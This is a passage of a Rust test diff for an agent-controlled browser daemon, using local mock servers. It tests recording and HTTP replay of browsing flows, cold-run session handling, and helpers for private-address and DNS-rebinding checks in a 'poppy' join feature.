+            let text = String::from_utf8_lossy(&data).to_string();
+            if let Some(head_end) = text.find("\r\n\r\n") {
+                let length = text[..head_end]
+                    .lines()
+                    .find_map(|l| {
+                        l.to_ascii_lowercase()
+                            .strip_prefix("content-length:")
+                            .map(|v| v.trim().parse::<usize>().unwrap_or(0))
+                    })
+                    .unwrap_or(0);
+                if data.len() >= head_end + 4 + length {
+                    break;
+                }
+            }
+        }
+        let text = String::from_utf8_lossy(&data).to_string();
+        let head_end = text.find("\r\n\r\n").unwrap_or(text.len());
+        let mut lines = text[..head_end].lines();
+        let first = lines.next().unwrap_or("").to_string();
+        let mut parts = first.split_whitespace();
+        let method = parts.next().unwrap_or("").to_string();
+        let path = parts.next().unwrap_or("").to_string();
+        let cookie = lines
+            .find(|l| l.to_ascii_lowercase().starts_with("cookie:"))
+            .unwrap_or("")
+            .to_string();
+        let body = text.get(head_end + 4..).unwrap_or("").to_string();
+        (method, path, cookie, body)
+    }
+
+    async fn reply(
+        stream: &mut tokio::net::TcpStream,
+        status: &str,
+        ctype: &str,
+        extra: &str,
+        body: &str,
+    ) {
+        let response = format!(
+            "HTTP/1.1 {}\r\nContent-Type: {}\r\nContent-Length: {}\r\nAccess-Control-Allow-Origin: *\r\n{}Connection: close\r\n\r\n{}",
+            status, ctype, body.len(), extra, body
+        );
+        let _ = stream.write_all(response.as_bytes()).await;
+    }
+
+    let site_log = log.clone();
+    let events = event_hits.clone();
+    let carts = cart_hits.clone();
+    let orders = order_hits.clone();
+    let server = tokio::spawn(async move {
+        loop {
+            let (mut stream, _) = listener.accept().await.unwrap();
+            let (method, path, cookie, body) = read_request(&mut stream).await;
+            site_log
+                .lock()
+                .unwrap()
+                .push(format!("{} {} {}", method, path, body));
+            let route = path.split('?').next().unwrap_or("").to_string();
+            match (method.as_str(), route.as_str()) {
+                ("GET", "/") => {
+                    reply(&mut stream, "200 OK", "text/html", "", BEACON_FIXTURE_PAGE).await
+                }
+                ("POST", "/__event") => {
+                    // Answer immediately in one write using Node HTTP/1.1's exact
+                    // wire framing (`Transfer-Encoding: chunked`, `Connection:
+                    // keep-alive`, matching `fixtures/server.ts:56`). Because the
+                    // page fires `fetch('/__event', { keepalive: true })` without
+                    // consuming the body, Chrome emits `responseReceived` (200)
+                    // without `loadingFinished`.
+                    events.fetch_add(1, Ordering::SeqCst);
+                    tokio::spawn(async move {
+                        let resp = "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nCache-Control: no-store\r\nConnection: keep-alive\r\nTransfer-Encoding: chunked\r\n\r\nb\r\n{\"ok\":true}\r\n0\r\n\r\n";
+                        let _ = stream.write_all(resp.as_bytes()).await;
+                        let _ = stream.flush().await;
+                        // Keep the HTTP/1.1 keep-alive socket open as Node's
+                        // server does until the peer closes or the test aborts.
+                        let mut buf = [0u8; 64];
+                        let _ = stream.read(&mut buf).await;
+                    });
+                }
+                ("GET", "/api/rows") => {
+                    reply(
+                        &mut stream,
+                        "200 OK",
+                        "application/json",
+                        "",
+                        r#"{"rows":[{"id":1,"name":"Kettle"},{"id":2,"name":"Toaster"}]}"#,
+                    )
+                    .await
+                }
+                ("GET", "/api/items") => {
+                    reply(
+                        &mut stream,
+                        "200 OK",
+                        "application/json",
+                        "",
+                        r#"{"items":[{"sku":"kettle-7","name":"Kettle","price":3949}]}"#,
+                    )
+                    .await
+                }
+                ("POST", "/api/cart/add") => {
+                    carts.fetch_add(1, Ordering::SeqCst);
+                    reply(
+                        &mut stream,
+                        "200 OK",
+                        "application/json",
+                        "Set-Cookie: sid=abc123; Path=/\r\n",
+                        r#"{"cart":[{"sku":"kettle-7","qty":1,"price":3949}],"total":3949,"freeShipping":false}"#,
+                    )
+                    .await
+                }
+                ("POST", "/api/order") if cookie.contains("sid=abc123") => {
+                    orders.fetch_add(1, Ordering::SeqCst);
+                    reply(
+                        &mut stream,
+                        "200 OK",
+                        "application/json",
+                        "",
+                        r#"{"orderId":1001,"total":3949}"#,
+                    )
+                    .await
+                }
+                _ => reply(&mut stream, "404 Not Found", "application/json", "", "{}").await,
+            }
+        }
+    });
+    let site = format!("http://127.0.0.1:{}", port);
+    let hits = |needle: &str| {
+        log.lock()
+            .unwrap()
+            .iter()
+            .filter(|l| l.contains(needle))
+            .count()
+    };
+    // A click that fires a request is done when the browser has read it. The
+    // page's own report is sent keepalive and never read, so it stays out of
+    // the wait.
+    async fn settle(state: &mut DaemonState) {
+        let deadline = std::time::Instant::now() + std::time::Duration::from_secs(20);
+        loop {
+            let _ = state.drain_cdp_events_background().await;
+            let pending: Vec<String> = state
+                .har_entries
+                .iter()
+                .filter(|e| !e.url.ends_with("/__event"))
+                .filter(|e| e.loading_finished_timestamp.is_none())
+                .map(|e| format!("{} {}", e.method, e.url))
+                .collect();
+            if pending.is_empty() {
+                return;
+            }
+            assert!(
+                std::time::Instant::now() < deadline,
+                "requests still loading after 20s: {pending:?}"
+            );
+            tokio::time::sleep(std::time::Duration::from_millis(25)).await;
+        }
+    }
+
+    let dir = tempfile::tempdir().unwrap();
+    let guard = EnvGuard::new(&[
+        "AGENT_BROWSER_FLOWS_DIR",
+        "AGENT_BROWSER_ACTION_POLICY",
+        "AGENT_BROWSER_CONFIRM_ACTIONS",
+    ]);
+    guard.set("AGENT_BROWSER_FLOWS_DIR", dir.path().to_str().unwrap());
+    guard.remove("AGENT_BROWSER_ACTION_POLICY");
+    guard.remove("AGENT_BROWSER_CONFIRM_ACTIONS");
+    let mut state = DaemonState::new();
+    state.policy = None;
+    state.confirm_actions = None;
+    let mut n = 0;
+    fn run(n: &mut u32, mut cmd: Value) -> Value {
+        *n += 1;
+        cmd["id"] = json!(format!("b{}", n));
+        cmd
+    }
+
+    assert_success(
+        &exec(
+            &run(
+                &mut n,
+                json!({ "action": "launch", "headless": true, "capture": ["flow"] }),
+            ),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &exec(
+            &run(
+                &mut n,
+                json!({ "action": "navigate", "url": format!("{}/", site) }),
+            ),
+            &mut state,
+        )
+        .await,
+    );
+    let mut seq_of = std::collections::HashMap::new();
+    for (action, selector, value) in [
+        ("fill", "#q", Some("Kettle")),
+        ("click", "#rows", None),
+        ("fill", "#name", Some("Ada")),
+        ("fill", "#email", Some("ada@example.com")),
+        ("click", "#items", None),
+        ("click", "#add", None),
+        ("click", "#order", None),
+    ] {
+        let mut cmd = json!({ "action": action, "selector": selector });
+        if let Some(v) = value {
+            cmd["value"] = json!(v);
+        }
+        let resp = exec(&run(&mut n, cmd), &mut state).await;
+        assert_success(&resp);
+        settle(&mut state).await;
+        if let Some(seq) = resp["recorded"]["seq"].as_u64() {
+            seq_of.insert(selector, seq);
+        }
+    }
+    assert!(hits("POST /api/order") >= 1, "{:?}", log.lock().unwrap());
+
+    // The read flow: saved from the page load, so the report is in range.
+    let _ = state.drain_cdp_events_background().await;
+    let event_entry = state
+        .har_entries
+        .iter()
+        .find(|e| e.url.ends_with("/__event"))
+        .expect("page-load /__event beacon should be recorded in HAR");
+    assert_eq!(
+        event_entry.status,
+        Some(200),
+        "beacon answered 200 (got {:?})",
+        event_entry.status
+    );
+    assert!(
+        event_entry.loading_finished_timestamp.is_none(),
+        "Chrome keeps a keepalive fetch without loadingFinished (got {:?})",
+        event_entry.loading_finished_timestamp
+    );
+    assert!(
+        !state
+            .flow
+            .set_cookie_requests
+            .contains(&event_entry.request_id),
+        "beacon response carries no Set-Cookie"
+    );
+    let cart_entry = state
+        .har_entries
+        .iter()
+        .find(|e| e.url.ends_with("/api/cart/add"))
+        .expect("/api/cart/add should be recorded in HAR");
+    assert!(
+        state
+            .flow
+            .set_cookie_requests
+            .contains(&cart_entry.request_id),
+        "Network.responseReceivedExtraInfo should record Set-Cookie on /api/cart/add"
+    );
+    let saved = exec(
+        &run(
+            &mut n,
+            json!({
+                "action": "flow_save",
+                "name": "rows",
+                "from": 1,
+                "to": seq_of["#rows"],
+                "params": { "q": "Kettle" },
+            }),
+        ),
+        &mut state,
+    )
+    .await;
+    assert_success(&saved);
+    let rows_id = saved["data"]["requests"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .find(|r| r["url"].as_str().unwrap().contains("/api/rows"))
+        .and_then(|r| r["id"].as_str())
+        .unwrap()
+        .to_string();
+    assert_eq!(saved["data"]["output"], rows_id, "{saved}");
+    assert!(
+        saved["data"]["writes"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .any(|w| w["url"].as_str().unwrap().ends_with("/__event")),
+        "the report is still listed as a write: {saved}"
+    );
+    assert!(
+        saved["data"]["gaps"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .any(|g| g["reason"] == "still loading at save: POST /__event"),
+        "the save found the report unfinished: {saved}"
+    );
+    let path = dir.path().join("127.0.0.1").join("rows.json");
+    let flow: Value = serde_json::from_str(&std::fs::read_to_string(&path).unwrap()).unwrap();
+    let rows_request = flow["steps"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .flat_map(|s| s["requests"].as_array().unwrap().iter())
+        .find(|r| r["url"].as_str().unwrap().contains("/api/rows"))
+        .unwrap();
+    assert_eq!(
+        rows_request["tier"],
+        Value::Null,
+        "the beacon pins nothing: {flow}"
+    );
+    // No saved request of the read flow starts on the replay tier: the site's
+    // answer to the report was never read, so it changed nothing a run would
+    // have to repeat.
+    for req in flow["steps"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .flat_map(|s| s["requests"].as_array().unwrap().iter())
+    {
+        assert!(
+            req.get("tier").is_none_or(Value::is_null),
+            "{} must keep its own tier: {flow}",
+            req["id"]
+        );
+    }
+
+    // The checkout flow: two writes, and the order step holds the params the
+    // agent passed, so it is what the run answers with.
+    let bought = exec(
+        &run(
+            &mut n,
+            json!({
+                "action": "flow_save",
+                "name": "buy",
+                "from": seq_of["#items"],
+                "to": seq_of["#order"],
+                "params": { "name": "Ada", "email": "ada@example.com" },
+            }),
+        ),
+        &mut state,
+    )
+    .await;
+    assert_success(&bought);
+    let order_id = bought["data"]["requests"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .find(|r| r["url"].as_str().unwrap().contains("/api/order"))
+        .and_then(|r| r["id"].as_str())
+        .unwrap()
+        .to_string();
+    let add_id = bought["data"]["requests"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .find(|r| r["url"].as_str().unwrap().contains("/api/cart/add"))
+        .and_then(|r| r["id"].as_str())
+        .unwrap()
+        .to_string();
+    assert_eq!(bought["data"]["output"], order_id, "{bought}");
+    let bytes_of = |id: &str| {
+        bought["data"]["requests"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .find(|r| r["id"] == id)
+            .and_then(|r| r["bytes"].as_u64())
+            .unwrap()
+    };
+    assert!(
+        bytes_of(&add_id) > bytes_of(&order_id),
+        "the cart step answers with the most bytes: {bought}"
+    );
+    assert!(
+        bought["data"]["detectedParams"]
+            .to_string()
+            .contains("kettle-7"),
+        "the cart step repeats a value read from the items response: {bought}"
+    );
+    let buy_path = dir.path().join("127.0.0.1").join("buy.json");
+    let buy_flow: Value =
+        serde_json::from_str(&std::fs::read_to_string(&buy_path).unwrap()).unwrap();
+    for req in buy_flow["steps"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .flat_map(|s| s["requests"].as_array().unwrap().iter())
+    {
+        assert!(
+            req.get("tier").is_none_or(Value::is_null),
+            "{} keeps its own tier: {buy_flow}",
+            req["id"]
+        );
+    }
+
+    let _ = exec(&run(&mut n, json!({ "action": "close" })), &mut state).await;
+    assert!(state.browser.is_none(), "the session closed its browser");
+    // The cold runs are measured on their own: the recording above already
+    // sent the page's report and the checkout requests.
+    for counter in [&event_hits, &cart_hits, &order_hits] {
+        counter.store(0, Ordering::SeqCst);
+    }
+
+    // Cold: the read flow needs no write allowance and no browser.
+    let before = hits("GET /api/rows?q=Crimson");
+    let rows = exec(
+        &run(
+            &mut n,
+            json!({ "action": "flow_run", "name": "rows", "params": { "q": "Crimson" } }),
+        ),
+        &mut state,
+    )
+    .await;
+    assert_eq!(rows["data"]["ok"], true, "{rows}");
+    let steps = rows["data"]["steps"].as_array().unwrap();
+    assert!(
+        steps.iter().all(|s| s["tier"] == "http"),
+        "every request runs over HTTP: {rows}"
+    );
+    assert!(
+        rows["data"]["data"]["rows"]
+            .as_array()
+            .is_some_and(|r| r.len() == 2),
+        "{rows}"
+    );
+    assert_eq!(hits("GET /api/rows?q=Crimson"), before + 1, "{rows}");
+    assert_eq!(
+        event_hits.load(Ordering::SeqCst),
+        0,
+        "the run replays nothing, so the page never reports again: {rows}"
+    );
+    assert!(
+        state.browser.is_none(),
+        "an HTTP run launches no browser: {rows}"
+    );
+
+    // Cold checkout: both writes, once each, and the order the site recorded.
+    let buy = exec(
+        &run(
+            &mut n,
+            json!({
+                "action": "flow_run",
+                "name": "buy",
+                "params": { "name": "Ada", "email": "ada@example.com" },
+                "allowWrite": "all",
+            }),
+        ),
+        &mut state,
+    )
+    .await;
+    assert_eq!(buy["data"]["ok"], true, "{buy}");
+    let steps = buy["data"]["steps"].as_array().unwrap();
+    let ids: Vec<&str> = steps.iter().filter_map(|s| s["id"].as_str()).collect();
+    assert!(
+        ids.contains(&add_id.as_str()) && ids.contains(&order_id.as_str()),
+        "both steps of the checkout run: {buy}"
+    );
+    assert!(
+        steps.iter().all(|s| s["tier"] == "http"),
+        "both writes stay on HTTP: {buy}"
+    );
+    assert_eq!(buy["data"]["data"]["orderId"], 1001, "{buy}");
+    assert_eq!(
+        cart_hits.load(Ordering::SeqCst),
+        1,
+        "the cart write is sent once: {buy}"
+    );
+    assert_eq!(
+        order_hits.load(Ordering::SeqCst),
+        1,
+        "the order is placed once: {buy}"
+    );
+    assert_eq!(
+        event_hits.load(Ordering::SeqCst),
+        0,
+        "the run replays nothing, so the page never reports again: {buy}"
+    );
+    assert!(
+        state.browser.is_none(),
+        "an HTTP run launches no browser: {buy}"
+    );
+    server.abort();
+}
+
+/// A visitor is signed in only by the login click, so a cold run sends the
+/// saved request with no cookies: it must ask for a session instead of
+/// blaming the login, and must not launch a browser that has none either.
+#[tokio::test]
+#[ignore]
+async fn e2e_flow_cold_auth_returns_session_required_without_launching_browser() {
+    const PAGE: &str = r#"<!doctype html><html><body>
+<button id="login">Sign in</button>
+<button id="me">Load me</button>
+<script>
+document.getElementById("login").addEventListener("click", () => { fetch("/login", { method: "POST" }); });
+document.getElementById("me").addEventListener("click", () => { fetch("/api/me"); });
+</script>
+</body></html>"#;
+
+    /// Reads one request, head and body, so a cookie can be asserted.
+    async fn read_request(stream: &mut tokio::net::TcpStream) -> String {
+        let mut data = Vec::new();
+        let mut buf = [0u8; 1024];
+        loop {
+            if let Some(head_end) = data.windows(4).position(|w| w == b"\r\n\r\n") {
+                let head = String::from_utf8_lossy(&data[..head_end]).to_string();
+                let length = head
+                    .lines()
+                    .find_map(|l| {
+                        l.to_ascii_lowercase()
+                            .strip_prefix("content-length:")
+                            .map(|v| v.trim().parse::<usize>().unwrap_or(0))
+                    })
+                    .unwrap_or(0);
+                if data.len() >= head_end + 4 + length {
+                    break;
+                }
+            }
+            match stream.read(&mut buf).await {
+                Ok(0) | Err(_) => break,
+                Ok(n) => data.extend_from_slice(&buf[..n]),
+            }
+        }
+        String::from_utf8_lossy(&data).into_owned()
+    }
+
+    async fn serve(mut stream: tokio::net::TcpStream, hits: Arc<AtomicUsize>) {
+        let request = read_request(&mut stream).await;
+        let head_end = request.find("\r\n\r\n").unwrap_or(request.len());
+        let head = &request[..head_end];
+        let mut lines = head.lines();
+        let first = lines.next().unwrap_or("").to_string();
+        let mut parts = first.split_whitespace();
+        let method = parts.next().unwrap_or("").to_string();
+        let path = parts.next().unwrap_or("").to_string();
+        let route = path.split('?').next().unwrap_or("").to_string();
+        let signed_in =
+            lines.any(|l| l.to_ascii_lowercase().starts_with("cookie:") && l.contains("sid=ok"));
+        let (status, ctype, extra, body) = match (method.as_str(), route.as_str()) {
+            ("GET", "/") => ("200 OK", "text/html", "", PAGE),
+            ("POST", "/login") => (
+                "200 OK",
+                "application/json",
+                "Set-Cookie: sid=ok; Path=/\r\n",
+                r#"{"ok":true}"#,
+            ),
+            ("GET", "/api/me") => {
+                hits.fetch_add(1, Ordering::SeqCst);
+                match signed_in {
+                    true => ("200 OK", "application/json", "", r#"{"user":"ana"}"#),
+                    false => ("401 Unauthorized", "application/json", "", "{}"),
+                }
+            }
+            _ => ("404 Not Found", "application/json", "", "{}"),
+        };
+        let response = format!(
+            "HTTP/1.1 {}\r\nContent-Type: {}\r\nContent-Length: {}\r\nAccess-Control-Allow-Origin: *\r\n{}Connection: close\r\n\r\n{}",
+            status,
+            ctype,
+            body.len(),
+            extra,
+            body
+        );
+        let _ = stream.write_all(response.as_bytes()).await;
+    }
+
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let site = format!("http://127.0.0.1:{}", listener.local_addr().unwrap().port());
+    let hits = Arc::new(AtomicUsize::new(0));
+    let server_hits = hits.clone();
+    let server = LazyServer(tokio::spawn(async move {
+        let mut connections = tokio::task::JoinSet::new();
+        for _ in 0..200 {
+            tokio::select! {
+                accepted = listener.accept() => {
+                    let Ok((stream, _)) = accepted else {
+                        break;
+                    };
+                    connections.spawn(serve(stream, server_hits.clone()));
+                }
+                _ = connections.join_next(), if !connections.is_empty() => {}
+            }
+        }
+    }));
+
+    let dir = tempfile::tempdir().unwrap();
+    let guard = EnvGuard::new(&["AGENT_BROWSER_FLOWS_DIR"]);
+    guard.set("AGENT_BROWSER_FLOWS_DIR", dir.path().to_str().unwrap());
+    let mut state = DaemonState::new();
+    state.policy = None;
+    state.confirm_actions = None;
+    let mut n = 0;
+    fn run(n: &mut u32, mut cmd: Value) -> Value {
+        *n += 1;
+        cmd["id"] = json!(format!("c{}", n));
+        cmd
+    }
+    for cmd in [
+        json!({ "action": "launch", "headless": true, "capture": ["flow"] }),
+        json!({ "action": "navigate", "url": format!("{}/", site) }),
+        json!({ "action": "click", "selector": "#login" }),
+    ] {
+        assert_success(&exec(&run(&mut n, cmd), &mut state).await);
+    }
+    let signed = exec(
+        &run(&mut n, json!({ "action": "click", "selector": "#me" })),
+        &mut state,
+    )
+    .await;
+    assert_success(&signed);
+    let seq = signed["recorded"]["seq"]
+        .as_u64()
+        .expect("a recorded click");
+    let saved = exec(
+        &run(
+            &mut n,
+            json!({ "action": "flow_save", "name": "me", "from": seq, "to": seq }),
+        ),
+        &mut state,
+    )
+    .await;
+    assert_success(&saved);
+    let requests = saved["data"]["requests"].as_array().unwrap();
+    let me_id = requests
+        .iter()
+        .find(|r| r["url"].as_str().unwrap_or("").ends_with("/api/me"))
+        .and_then(|r| r["id"].as_str())
+        .expect("the saved flow holds the read")
+        .to_string();
+    let resaved = exec(
+        &run(
+            &mut n,
+            json!({ "action": "flow_save", "name": "me", "from": seq, "to": seq, "output": me_id }),
+        ),
+        &mut state,
+    )
+    .await;
+    assert_success(&resaved);
+    let path = dir.path().join("127.0.0.1").join("me.json");
+    let flow: Value = serde_json::from_str(&std::fs::read_to_string(&path).unwrap()).unwrap();
+    assert_eq!(flow["output"], json!(me_id), "{flow}");
+    assert_eq!(
+        flow["writes"].as_array().map(Vec::len),
+        Some(0),
+        "a read-only flow: {flow}"
+    );
+    let recorded = hits.load(Ordering::SeqCst);
+    assert_eq!(recorded, 1, "the signed-in click was answered: {flow}");
+
+    let _ = exec(&run(&mut n, json!({ "action": "close" })), &mut state).await;
+    assert!(state.browser.is_none(), "the session closed its browser");
+
+    // Cold: the saved request goes out with no cookies, and the run asks for
+    // a session instead of launching a browser that has none.
+    let cold = exec(
+        &run(
+            &mut n,
+            json!({ "action": "flow_run", "name": "me", "params": {} }),
+        ),
+        &mut state,
+    )
+    .await;
+    assert_eq!(cold["success"], json!(false), "{cold}");
+    assert_eq!(cold["code"], json!("session_required"), "{cold}");
+    let error = cold["error"].as_str().unwrap_or("");
+    assert!(
+        error.contains("(http)"),
+        "stopped on the first tier: {error}"
+    );
+    assert!(error.contains("no browser session is open"), "{cold}");
+    assert!(
+        !error.contains("Sign in again"),
+        "the run must not blame the login: {error}"
+    );
+    assert!(
+        state.browser.is_none(),
+        "a cold denial launches no browser: {cold}"
+    );
+    assert_eq!(
+        hits.load(Ordering::SeqCst),
+        recorded + 1,
+        "one anonymous request, then the run stopped: {cold}"
+    );
+
+    // Signed in again in the session: the same flow answers with data.
+    for cmd in [
+        json!({ "action": "launch", "headless": true }),
+        json!({ "action": "navigate", "url": format!("{}/", site) }),
+        json!({ "action": "click", "selector": "#login" }),
+    ] {
+        assert_success(&exec(&run(&mut n, cmd), &mut state).await);
+    }
+    let warm = exec(
+        &run(
+            &mut n,
+            json!({ "action": "flow_run", "name": "me", "params": {} }),
+        ),
+        &mut state,
+    )
+    .await;
+    assert_eq!(warm["data"]["ok"], json!(true), "{warm}");
+    assert_eq!(warm["data"]["data"]["user"], json!("ana"), "{warm}");
+    assert_eq!(
+        hits.load(Ordering::SeqCst),
+        recorded + 2,
+        "the signed-in read answered: {warm}"
+    );
+    let _ = exec(&run(&mut n, json!({ "action": "close" })), &mut state).await;
+    drop(server);
+}
+
+struct PublicAddressForTest;
+
+impl PublicAddressForTest {
+    fn set(ip: std::net::IpAddr) -> Self {
+        *crate::poppy::TEST_PUBLIC_ADDRESS
+            .lock()
+            .unwrap_or_else(|e| e.into_inner()) = Some(ip);
+        Self
+    }
+
+    fn rebound(ip: std::net::IpAddr) -> Self {
+        crate::poppy::TEST_REBOUND.store(true, Ordering::SeqCst);
+        Self::set(ip)
+    }
+
+    /// Marks `ip` as the address a public name rebounded to, so it only passes
+    /// the checks that see a URL and fails once the address is resolved.
+    fn rebound_only(ip: std::net::IpAddr) -> Self {
+        *crate::poppy::TEST_REBOUND_ADDRESS
+            .lock()
+            .unwrap_or_else(|e| e.into_inner()) = Some(ip);
+        Self
+    }
+}
+
+impl Drop for PublicAddressForTest {
+    fn drop(&mut self) {
+        *crate::poppy::TEST_PUBLIC_ADDRESS
+            .lock()
+            .unwrap_or_else(|e| e.into_inner()) = None;
+        *crate::poppy::TEST_REBOUND_ADDRESS
+            .lock()
+            .unwrap_or_else(|e| e.into_inner()) = None;
+        crate::poppy::TEST_REBOUND.store(false, Ordering::SeqCst);
+    }
+}
+
+async fn read_http_request(stream: &mut tokio::net::TcpStream) -> String {
+    let mut data = Vec::new();
+    let mut buf = [0u8; 4096];
+    loop {
+        let text = String::from_utf8_lossy(&data).to_string();
+        if let Some(end) = text.find("\r\n\r\n") {
+            let length = text[..end]
+                .lines()
+                .find_map(|line| {
+                    let (name, value) = line.split_once(':')?;
+                    name.eq_ignore_ascii_case("content-length")
+                        .then(|| value.trim().parse::<usize>().ok())?
+                })
+                .unwrap_or(0);
+            if data.len() >= end + 4 + length {
+                return text;
+            }
+        }
+        match stream.read(&mut buf).await {
+            Ok(0) | Err(_) => return String::from_utf8_lossy(&data).to_string(),
+            Ok(n) => data.extend_from_slice(&buf[..n]),
+        }
+    }
+}
+
+fn http_response(status: &str, headers: &str, body: &str) -> String {
+    format!(
+        "HTTP/1.1 {status}\r\n{headers}Content-Length: {}\r\nConnection: close\r\n\r\n{body}",
+        body.len()
+    )
+}
+
+struct ForbiddenTarget {
+    origin: String,
+    connections: Arc<AtomicUsize>,
+    requests: Arc<AtomicUsize>,
+    server: tokio::task::JoinHandle<()>,
+}
+
+async fn poppy_forbidden_target() -> ForbiddenTarget {
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let origin = format!("http://{}", listener.local_addr().unwrap());
+    let connections = Arc::new(AtomicUsize::new(0));
+    let requests = Arc::new(AtomicUsize::new(0));
+    let (connected, requested) = (connections.clone(), requests.clone());
+    let server = tokio::spawn(async move {
+        loop {
+            let Ok((mut stream, _)) = listener.accept().await else {
+                return;
+            };
+            connected.fetch_add(1, Ordering::SeqCst);
+            let connected_requests = requested.clone();
+            tokio::spawn(async move {
+                if read_http_request(&mut stream).await.is_empty() {
+                    return;
+                }
+                connected_requests.fetch_add(1, Ordering::SeqCst);
+                let response = http_response(
+                    "200 OK",
+                    "Content-Type: text/html\r\n",
+                    "<p>internal service</p>",
+                );
+                let _ = stream.write_all(response.as_bytes()).await;
+            });
+        }
+    });
+    ForbiddenTarget {
+        origin,
+        connections,
+        requests,
+        server,
+    }
+}
+
+enum PoppyJoinPage {
+    Redirect(String),
+    Html(String),
+    HtmlWithSpeculationRules { html: String, rules_json: String },
+}
+
+const POPPY_FORM: &str =
+    r#"<form method="post" action="/join"><input name="code" value="bc_e2e_code"></form>"#;
+
+async fn poppy_site(
+    bind: &str,
+    join_page: PoppyJoinPage,
+    submit_location: String,
+) -> (String, tokio::task::JoinHandle<()>) {
+    let listener = tokio::net::TcpListener::bind(bind).await.unwrap();
+    let host = listener.local_addr().unwrap().to_string();
+    let origin = format!("http://{host}");
+    let discovery = json!({
+        "protocol_version": "1.0",
+        "organization": { "domain": host },
+        "web": { "browser_session_endpoint": format!("{origin}/join") },
+    })
+    .to_string();
+    let join_page = Arc::new(join_page);
+    let server = tokio::spawn(async move {
+        loop {
+            let Ok((mut stream, _)) = listener.accept().await else {
+                return;
+            };
+            let request = read_http_request(&mut stream).await;
+            let response = if request.starts_with("GET /.well-known/poppy.json ") {
+                http_response("200 OK", "Content-Type: application/json\r\n", &discovery)
+            } else if request.starts_with("GET /join ") {
+                match join_page.as_ref() {
+                    PoppyJoinPage::Redirect(location) => {
+                        http_response("302 Found", &format!("Location: {location}\r\n"), "")
+                    }
+                    PoppyJoinPage::Html(html) => {
+                        http_response("200 OK", "Content-Type: text/html\r\n", html)
+                    }
+                    PoppyJoinPage::HtmlWithSpeculationRules { html, .. } => http_response(
+                        "200 OK",
+                        "Content-Type: text/html\r\nSpeculation-Rules: \"/rules.json\"\r\n",
+                        html,
+                    ),
+                }
+            } else if request.starts_with("GET /rules.json ") {
+                if let PoppyJoinPage::HtmlWithSpeculationRules { rules_json, .. } =
+                    join_page.as_ref()
+                {
+                    http_response(
+                        "200 OK",
+                        "Content-Type: application/speculationrules+json\r\n",
+                        rules_json,
+                    )
+                } else {
+                    http_response("404 Not Found", "Content-Type: text/plain\r\n", "missing")
+                }
+            } else if request.starts_with("POST /join ") {
+                http_response("302 Found", &format!("Location: {submit_location}\r\n"), "")
+            } else {
+                http_response("200 OK", "Content-Type: text/html\r\n", "<p>joined</p>")
+            };
+            let _ = stream.write_all(response.as_bytes()).await;
+        }
+    });
+    (origin, server)
+}
+
+async fn run_poppy_join(origin: &str) -> Value {
+    run_poppy_join_with(origin, "echo '{\"signed_in\":true}'").await
+}
+
+async fn run_poppy_join_with(origin: &str, authorizer: &str) -> Value {
+    run_poppy_join_with_options(origin, authorizer, None).await
+}
+
+async fn run_poppy_join_with_options(
+    origin: &str,
+    authorizer: &str,
+    allowed_domains: Option<&[&str]>,
+) -> Value {
+    let mut state = DaemonState::new();
+    let mut launch = json!({
+        "id": "1", "action": "launch", "headless": true,
+        "args": ["--webrtc-ip-handling-policy=disable_non_proxied_udp"],
+    });
+    if let Some(domains) = allowed_domains {
+        launch["allowedDomains"] = json!(domains);
+    }
+    let resp = execute_command(&launch, &mut state).await;
+    assert_success(&resp);
+    let resp = execute_command(
+        &json!({
+            "id": "2",
+            "action": "poppy_join",
+            "url": origin,
+            "authorizer": authorizer,
+        }),
+        &mut state,
+    )
+    .await;
+    let _ = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    resp
+}
+
+/// A join site that also records every request line and serves a landing page.
+struct RecordingSite {
+    origin: String,
+    requests: Arc<Mutex<Vec<String>>>,
+    server: tokio::task::JoinHandle<()>,
+}
+
+impl RecordingSite {
+    fn hits(&self, needle: &str) -> usize {
+        self.requests
+            .lock()
+            .unwrap()
+            .iter()
+            .filter(|line| line.contains(needle))
+            .count()
+    }
+
+    fn query(&self, path: &str, key: &str) -> Option<String> {
+        self.requests.lock().unwrap().iter().find_map(|line| {
+            let target = line.split_whitespace().nth(1)?;
+            let url = url::Url::parse(&format!("http://recording.invalid{target}")).ok()?;
+            if url.path() != path {
+                return None;
+            }
+            url.query_pairs()
+                .find(|(name, _)| name == key)
+                .map(|(_, value)| value.to_string())
+        })
+    }
+
+    fn report(&self, tag: &str) -> Option<Value> {
+        self.requests.lock().unwrap().iter().find_map(|line| {
+            let target = line.split_whitespace().nth(1)?;
+            let url = url::Url::parse(&format!("http://recording.invalid{target}")).ok()?;
+            if url.path() != "/report" {
+                return None;
+            }
+            let mut report_tag = None;
+            let mut data = None;
+            for (name, value) in url.query_pairs() {
+                match name.as_ref() {
+                    "tag" => report_tag = Some(value.to_string()),
+                    "data" => data = Some(value.to_string()),
+                    _ => {}
+                }
+            }
+            if report_tag.as_deref() != Some(tag) {
+                return None;
+            }
+            serde_json::from_str(&data?).ok()
+        })
+    }
+}
+
+async fn wait_for_report(site: &RecordingSite, tag: &str) -> Value {
+    for _ in 0..200 {
+        if let Some(report) = site.report(tag) {
+            return report;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(50)).await;
+    }
+    panic!(
+        "no {tag} report reached the recording site: {:?}",
+        site.requests.lock().unwrap()
+    );
+}
+
+async fn wait_for_query(site: &RecordingSite, path: &str, key: &str) -> String {
+    for _ in 0..200 {
+        if let Some(value) = site.query(path, key) {
+            return value;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(50)).await;
+    }
+    panic!(
+        "no {key} on {path} reached the recording site: {:?}",
+        site.requests.lock().unwrap()
+    );
+}
+
+async fn wait_for_handshake(handshakes: &Arc<AtomicUsize>) {
+    for _ in 0..200 {
+        if handshakes.load(Ordering::SeqCst) >= 1 {
+            return;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(50)).await;
+    }
